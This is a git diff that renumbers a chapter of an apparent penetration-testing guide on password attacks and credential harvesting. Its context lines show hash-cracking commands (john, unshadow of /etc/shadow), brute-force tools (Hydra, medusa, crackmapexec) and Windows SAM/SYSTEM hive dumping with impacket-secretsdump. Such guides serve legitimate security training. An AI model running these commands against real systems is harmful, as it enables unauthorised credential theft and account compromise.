@@ -1,8 +1,8 @@
-# 13 — Password Attacks & Credential Harvesting
+# 12 — Password Attacks & Credential Harvesting
 
 [← Back to index](README.md)
 
-## 13.1 Offline Hash Cracking
+## 12.1 Offline Hash Cracking
 
 ```bash
 # Identify hash type
@@ -28,7 +28,7 @@ john hashes.txt --format=nt --wordlist=rockyou.txt
 unshadow /etc/passwd /etc/shadow > combined.txt && john combined.txt
 ```
 
-## 13.2 Online Brute Force
+## 12.2 Online Brute Force
 
 ```bash
 # Hydra
@@ -46,7 +46,7 @@ crackmapexec winrm TARGET -u user -p pass
 medusa -h TARGET -u admin -P rockyou.txt -M ssh
 ```
 
-## 13.3 Credential Hunting — Windows
+## 12.3 Credential Hunting — Windows
 
 ```powershell
 # Registry passwords
@@ -73,7 +73,7 @@ reg save HKLM\SYSTEM C:\Temp\SYSTEM
 # From Kali: impacket-secretsdump -sam SAM -system SYSTEM LOCAL
 ```
 
-## 13.4 Credential Hunting — Linux
+## 12.4 Credential Hunting — Linux
 
 ```bash
 # Config files with passwords
@@ -95,4 +95,4 @@ find / -name '*.bak' -o -name '*.old' -o -name '*.backup' 2>/dev/null
 
 ---
 
-[← Prev: 12 — Windows Privilege Escalation](12-windows-privilege-escalation.md) | [Next: 14 — Active Directory Attacks →](14-active-directory-attacks.md)
+[← Prev: 11 — Windows Privilege Escalation](12-windows-privilege-escalation.md) | [Next: 13 — Active Directory Attacks →](14-active-directory-attacks.md)
